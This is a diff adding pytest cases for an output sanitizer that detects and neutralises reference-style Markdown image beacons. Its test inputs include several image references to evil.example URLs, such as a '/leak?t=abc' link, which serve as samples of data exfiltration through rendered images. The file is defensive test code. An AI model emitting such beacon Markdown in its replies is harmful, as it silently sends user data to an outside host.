@@ -145,3 +145,35 @@ def test_img_with_only_a_data_src_is_not_a_beacon():
     out = OutputSanitizer.sanitize(raw, SandboxPolicy())
     assert out.beacons_removed == []
     assert out.cleaned_text == raw
+
+
+@pytest.mark.parametrize(
+    "raw, url, alt",
+    [
+        ("See ![logo][1]\n\n[1]: https://evil.example/leak?t=abc", "https://evil.example/leak?t=abc", "logo"),
+        ("![pixel][]\n\n[pixel]: <https://evil.example/p.png> \"t\"", "https://evil.example/p.png", "pixel"),
+        ("![Track]\n\n[track]: //evil.example/x", "//evil.example/x", "Track"),
+        ("![a][Leak  Ref]\n[leak ref]:\n   https://evil.example/y", "https://evil.example/y", "a"),
+    ],
+)
+def test_strip_reference_style_beacon(raw, url, alt):
+    # The URL of a reference style image sits in a definition elsewhere,
+    # and a renderer fetches it just as it does an inline image.
+    out = OutputSanitizer.sanitize(raw, SandboxPolicy())
+    assert out.beacons_removed == [url]
+    assert f"[BEACON NEUTRALIZED: {alt}]" in out.cleaned_text
+    assert "![" not in out.cleaned_text
+
+
+@pytest.mark.parametrize(
+    "raw",
+    [
+        "![diagram][d]\n\n[d]: ./docs/diagram.png",
+        "![a][missing]\n\n[a]: https://example.com/x",
+        "Read [the docs][1].\n\n[1]: https://example.com/docs",
+    ],
+)
+def test_reference_images_without_remote_definition_are_kept(raw):
+    out = OutputSanitizer.sanitize(raw, SandboxPolicy())
+    assert out.beacons_removed == []
+    assert out.cleaned_text == raw
